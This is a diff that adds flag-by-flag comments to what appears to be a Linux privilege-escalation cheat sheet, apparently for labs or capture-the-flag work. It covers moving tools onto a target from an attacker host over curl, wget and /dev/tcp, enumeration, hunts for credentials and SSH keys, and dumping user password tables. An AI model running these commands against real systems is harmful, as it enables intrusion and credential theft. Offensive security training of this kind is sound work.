@@ -707,15 +707,20 @@ Always work in `/dev/shm` (RAM filesystem, volatile and doesn't write to disk):
 ```bash
 # 1. On your Kali machine (inside the files/ folder):
 #> Serve your tools over HTTP in one command: the simplest, most compatible transfer method
+#- python3 -m http.server 80 : starts an HTTP server serving the current folder on port 80
 cd files/ && python3 -m http.server 80
 
 # 2. On the target (download into /dev/shm with curl):
 #> /dev/shm is writable on almost every system and leaves no trace on disk (it's volatile RAM)
+#- curl -s : silent download
+#- -o linpeas.sh : saves the response under this file name
+#- chmod +x : makes the file executable
 cd /dev/shm
 curl -s http://$TUN0/linpeas.sh -o linpeas.sh && chmod +x linpeas.sh
 
 # 3. Or with wget:
 #> Alternative to curl when it isn't installed: wget is present almost everywhere
+#- wget -O chisel : saves the downloaded file under this name (output document)
 wget http://$TUN0/chisel -O chisel && chmod +x chisel
 ```
 
@@ -723,10 +728,14 @@ wget http://$TUN0/chisel -O chisel && chmod +x chisel
 ```bash
 # 1. On your Kali machine (send the file over a TCP socket):
 #> When curl/wget/nc aren't available on the target: a local nc sends the raw file over a socket
+#- nc -lvnp 9000 : netcat listening, verbose, no DNS, port 9000
+#- < files/chisel : sends the file's contents to whoever connects
 nc -lvnp 9000 < files/chisel
 
 # 2. On the target (read straight from the kernel socket):
 #> /dev/tcp is a bash kernel feature, not an external binary: works even on "bare" systems
+#- cat < /dev/tcp/IP/9000 : reads the bytes from the TCP connection bash opens
+#- > /dev/shm/chisel : saves the received stream into the file
 cat < /dev/tcp/$TUN0/9000 > /dev/shm/chisel
 chmod +x /dev/shm/chisel
 ```
@@ -735,10 +744,12 @@ chmod +x /dev/shm/chisel
 ```bash
 # 1. On your Kali machine (encode the file to base64 on a single line):
 #> Last resort when there's no direct connectivity at all: turns the file into copy-pasteable text
+#- base64 -w 0 : encodes to base64 with no line wrapping (one single line, easier to copy)
 base64 -w 0 files/exploit > /tmp/exploit.b64 && cat /tmp/exploit.b64
 
 # 2. On the target (paste the string and decode it):
 #> Paste the string into the remote shell and decode it: works even on isolated or filtered networks
+#- base64 -d : decodes the base64 string back into the original binary file
 echo "<BASE64_STRING>" | base64 -d > /dev/shm/exploit
 chmod +x /dev/shm/exploit
 ```
@@ -753,44 +764,63 @@ Often the initial foothold gives you a service user (`www-data`, `asterisk`, `no
 ```bash
 # 1. Identify the user, UID, all group memberships and interactive logins
 #> First orientation after the foothold: who you are and which "real" users exist to move laterally toward
+#- id : shows UID, GID and all groups of the current user
+#- groups : lists just the group names
+#- grep -E -v 'nologin|false' : excludes (-v) service accounts with no interactive shell
 whoami && id && groups
 cat /etc/passwd | grep -E -v 'nologin|false'
 
 # 2. Files owned by the current user (excludes /proc, /sys, /dev, venv, node_modules)
 #> See only the files that really belong to you, filtering out system and dependency noise
+#- find / -user $(whoami) : searches from / for files you own
+#- 2>/dev/null : discards "Permission denied" errors
+#- grep -v -E '<pattern>' : strips system and dependency noise from the output
 find / -user $(whoami) 2>/dev/null | grep -v -E '^/(proc|sys|dev)|venv|\.venv|site-packages|node_modules'
 
 # 3. Files belonging to a specific group of the user
 #> A secondary group often grants access to files the single user wouldn't have (e.g. the "adm" group over logs)
+#- find / -group <name> : searches for files belonging to the given group
 find / -group <GROUP_NAME> 2>/dev/null | grep -v -E '^/(proc|sys|dev)|venv|\.venv|site-packages|node_modules'
 
 # 4. Automatic scanner across every secondary group the current user belongs to
 #> Automates the previous check across ALL your groups in one shot
+#- for g in $(id -Gn) : iterates over all the current user's group names
+#- find / -group "$g" : for each group, searches the files belonging to it
 for g in $(id -Gn); do echo -e "\n[+] Files belonging to group: $g"; find / -group "$g" 2>/dev/null | grep -v -E '^/(proc|sys|dev)|venv|\.venv|site-packages|node_modules'; done
 
 # 5. Files READABLE by the current user (-readable)
 #> Maps everything you can read: other people's credentials, keys and configs often end up here through loose permissions
+#- -readable : finds only files readable by the current user
+#- -type f : limits to regular files (no directories)
 find / -readable -type f 2>/dev/null | grep -v -E '^/(proc|sys|dev|usr|lib)|venv|\.venv|site-packages|node_modules'
 # Quick focus on the most sensitive directories:
 #> A targeted version of the previous search: skip the noise and look right where credentials usually hide
+#- path list : restricts the search to the folders where credentials most often end up
 find /etc /home /opt /var/backups /var/www /srv /tmp -readable -type f 2>/dev/null
 
 # 6. Files and directories WRITABLE by the user or their groups (-writable)
 #> A writable file run as root, or a writable folder, opens direct privesc (see section 13)
+#- -writable : finds objects writable by the current user
+#- -type f / -type d : limits to files or directories respectively
 find / -writable -type f 2>/dev/null | grep -v -E '^/(proc|sys|dev)|venv|\.venv|site-packages|node_modules'
 find / -writable -type d 2>/dev/null | grep -v -E '^/(proc|sys|dev)|venv|\.venv|site-packages|node_modules'
 
 # 7. Files EXECUTABLE by the current user (-executable in non-standard paths)
 #> Binaries outside the standard paths are often custom admin scripts: worth a look
+#- -executable : finds files you can execute
+#- non-standard paths : limits to /opt /home /var etc. where custom scripts live
 find /opt /home /var /tmp /dev/shm /srv -executable -type f 2>/dev/null | grep -v -E 'venv|\.venv|site-packages|node_modules'
 
 # 8. Files with extended ACLs (Access Control Lists, flagged with '+' in 'ls -l')
 #> ACLs grant permissions invisible to plain `ls -l`: a "closed" file might still be yours
 # ACLs can grant specific r/w/x permissions to your user or group invisibly to regular 'ls'
+#- getfacl -s : skips files with only base ACLs (shows only those with extended ACLs)
+#- -R : recurses into the listed folders
 getfacl -s -R /etc /opt /home /var 2>/dev/null
 
 # 9. Inspect past command history
 #> Previous shells' history can contain passwords, sudo commands or useful paths left by other users
+#- cat ~/.bash_history ~/.zsh_history ~/.python_history : reads the shells' history files (if readable)
 cat ~/.bash_history ~/.zsh_history ~/.python_history 2>/dev/null
 ```
 
@@ -798,19 +828,27 @@ cat ~/.bash_history ~/.zsh_history ~/.python_history 2>/dev/null
 ```bash
 # 1. Full process tree (excludes kernel threads for a clean view)
 #> See the real process hierarchy: understand which service launched what, and with which arguments
+#- ps -ef : lists all processes in full format (user, PID, PPID, command)
+#- --forest : shows the parent-child hierarchy as a tree
+#- grep -v "\[.*\]" : excludes kernel threads (the ones in square brackets)
 ps -ef --forest | grep -v "\[.*\]"
 
 # 2. Processes run by root, with full arguments and commands
 #> Root process arguments sometimes contain passwords or interesting paths passed in cleartext on the command line
+#- ps auxww : all processes with the full command line (ww = no truncation)
+#- grep '^root' : keeps only root's processes
 ps auxww | grep '^root' | grep -v "\[.*\]"
 
 # 3. Currently active Systemd services
 #> Running services indicate which daemons are up (often as root) and potential abuse vectors
+#- list-units --type=service : lists service-type units
+#- --state=running : only the running ones (--all = inactive ones too)
 systemctl list-units --type=service --state=running 2>/dev/null
 systemctl list-units --type=service --all
 
 # 4. Scheduled Systemd timers (the modern cron job replacement)
 #> Systemd timers are the modern cron: a root timer running a writable script is immediate privesc
+#- list-timers --all : lists all timers (including ones not yet fired)
 systemctl list-timers --all 2>/dev/null
 ```
 
@@ -821,21 +859,28 @@ Don't blindly check every package by hand: start from the active or activatable 
 ```bash
 # Upgradable packages and their installed/candidate versions
 #> An unpatched package is often the fastest privesc on dated machines
+#- apt list --upgradable : lists packages with a newer version available
 apt list --upgradable 2>/dev/null
 
 # Exact version of a specific package
 #> Confirms the exact version of the suspicious package to compare against the distro's CVE advisories
+#- dpkg-query -W -f='...' : shows package names and versions in the given format
+#- apt-cache policy <pkg> : shows a package's installed and candidate versions
 dpkg-query -W -f='${Package} ${Version}\n' packagekit packagekit-tools 2>/dev/null
 apt-cache policy packagekit packagekit-tools 2>/dev/null
 
 # Find PackageKit/Polkit services and D-Bus status
 #> PackageKit/Polkit often run with elevated privileges via D-Bus: check if they're active before searching for CVEs
+#- systemctl list-units --all : lists all units; the grep filters PackageKit/Polkit
+#- busctl list : lists the services registered on the system D-Bus
 systemctl list-units --all 2>/dev/null | grep -iE 'packagekit|polkit'
 ps auxww | grep -iE 'packagekit|polkit' | grep -v grep
 busctl list 2>/dev/null | grep -iE 'packagekit|policykit'
 
 # CVE audit of Ubuntu/Debian packages (if installed)
 #> When available, these tools automatically cross-reference installed packages against the distro's CVE database
+#- debsecan --suite "$(lsb_release -cs)" : checks known CVEs for the running release
+#- --format summary : summary output instead of per-package detail
 debsecan --suite "$(lsb_release -cs)" --format summary 2>/dev/null
 ubuntu-security-status 2>/dev/null
 pro security-status 2>/dev/null
@@ -847,10 +892,14 @@ Triage example: if `apt list --upgradable` shows `packagekit` with an installed 
 ```bash
 # 1. Read every enabled Nginx config and vhost
 #> Nginx configs often reveal other vhosts, internal proxied services, and paths external fuzzing never found
+#- cat <files...> : concatenates and prints the main config files and enabled vhosts
 cat /etc/nginx/nginx.conf /etc/nginx/sites-enabled/* /etc/nginx/conf.d/* 2>/dev/null
 
 # 2. Look for proxy_pass rules, root paths and allow/deny restrictions
 #> A proxy_pass to localhost:PORT indicates an internal service reachable only by going through here
+#- grep -r : recursive search through the config folder
+#- -n : shows the line number of each match
+#- -E '<pattern>' : extended regex matching key directives (proxy_pass, root, allow/deny...)
 grep -rn -E 'proxy_pass|root|fastcgi_pass|allow|deny|auth_basic' /etc/nginx/ 2>/dev/null
 ```
 
@@ -858,18 +907,28 @@ grep -rn -E 'proxy_pass|root|fastcgi_pass|allow|deny|auth_basic' /etc/nginx/ 2>/
 ```bash
 # 1. Explore typical application directories
 #> Local applications (web, backend) almost always hide reusable credentials: start here
+#- ls -l : detailed listing (permissions, owner, size)
+#- -a : also shows hidden files (dotfiles like .env)
 ls -la /var/www /opt /app /srv ~/ 2>/dev/null
 
 # 2. Look for config files (.env, yaml, toml, json, ini, conf)
 #> Config files are the most likely place to find database or API credentials in cleartext
+#- -maxdepth 4 : limits the search to 4 levels deep (faster)
+#- -type f : regular files only
+#- \( -name "*.env" -o ... \) : the set of config extensions to look for (logical OR)
 find /var/www /opt /app ~/ /etc -maxdepth 4 -type f \( -name "*.env" -o -name "*.json" -o -name "*.yaml" -o -name "*.toml" -o -name "*.conf" -o -name "*.ini" \) 2>/dev/null | grep -v -E 'node_modules|\.git|vendor|cache|venv|\.venv|site-packages'
 
 # 3. Search application sources for API keys, passwords and secrets
 #> Wide-net grep through sources: credentials are often hardcoded instead of living in a config file
+#- grep -r : recursive search through the sources
+#- -n : line number
+#- -i : case-insensitive
+#- -E '<pattern>' : regex with the typical secret keywords
 grep -rn -i -E 'password|secret|token|api_key|jwt|auth|credential' /var/www /opt /app ~/ 2>/dev/null | grep -v -E 'node_modules|\.git|vendor|cache|venv|\.venv|site-packages|test'
 
 # 4. Search for exposed private SSH keys
 #> A found private key lets you log in as another user over SSH with no password needed
+#- find / -name "id_rsa" -o -name ... : searches for the usual private-key file names (-o = OR)
 find / -name "id_rsa" -o -name "id_ecdsa" -o -name "*.pem" 2>/dev/null
 ```
 
@@ -877,18 +936,27 @@ find / -name "id_rsa" -o -name "id_ecdsa" -o -name "*.pem" 2>/dev/null
 ```bash
 # 1. Search backend sources for API routes and paths
 #> Reading the source code reveals undocumented internal endpoints that external web fuzzing can't find
+#- grep -r -n : recursive search with line numbers
+#- -E '<pattern>' : regex matching route definitions (Flask @app.route, Express app.get, etc.)
 grep -rn -E '(@app\.route|app\.(get|post|put|delete)|/api/|route\()' /var/www /opt /app ~/ 2>/dev/null
 
 # 2. Show listening TCP/UDP ports with a clean Protocol/Address/Systemd-service mapping (even as non-root)
 #> Ports listening only on localhost are internal, unexposed services: often reachable only from here, a huge advantage
+#- ss -t -u : shows TCP and UDP sockets
+#- -l : listening ones only
+#- -p : shows the owning process; -n numeric; -e extended info
+#- awk / column -t : reformats the output into aligned columns
 ss -tulpne | awk 'NR>1 {print $1, $5, $(NF-1)}' | column -t
 
 # 3. Standard fallback for open ports on localhost
 #> Alternative when ss isn't available or permissions limit the previous command's output
+#- ss -tulpn : same view without reformatting; netstat -tulpn as a fallback if ss is missing
 ss -tulpn || netstat -tulpn
 
 # 4. Local UNIX sockets and active IPC channels
 #> UNIX sockets (e.g. Docker, DB) sometimes need no authentication if already reachable locally
+#- ss -x : shows UNIX sockets
+#- -a : all (including non-listening); -p owning process
 ss -x -a -p 2>/dev/null || netstat -x -p 2>/dev/null
 ```
 
@@ -896,11 +964,18 @@ ss -x -a -p 2>/dev/null || netstat -x -p 2>/dev/null
 ```bash
 # Local MySQL (using credentials found in config files):
 #> With the credentials found in the app's config files, access the local database directly and dump the users
+#- -u $USER : database user
+#- -p$PASS : password attached to the flag with no space (required for -p)
+#- -D <DB> : selects the database to use
+#- -e "<query>" : runs the query and exits (non-interactive mode)
 mysql -u $USER -p$PASS -e "SHOW DATABASES;"
 mysql -u $USER -p$PASS -D <DB> -e "SELECT username, password FROM users;"
 
 # Local SQLite:
 #> SQLite requires no credentials: just find the .db file and open it directly
+#- find / -name "*.db" -o ... : searches for the typical SQLite database files (-o = OR)
+#- sqlite3 <file> ".tables" : lists the database's tables
+#- sqlite3 <file> "<query>" : runs an SQL query against the file
 find / -name "*.db" -o -name "*.sqlite" -o -name "*.sqlite3" 2>/dev/null
 sqlite3 database.db ".tables"
 sqlite3 database.db "SELECT * FROM users;"
@@ -911,6 +986,7 @@ As soon as you find or crack a password:
 ```bash
 # Switch to the identified user by entering the found password
 #> Lateral movement: from a service user (www-data) to a real user, often a necessary step before root
+#- su - <user> : becomes the given user; the dash loads their full login environment (HOME, PATH, profile)
 su - <username>
 ```
 
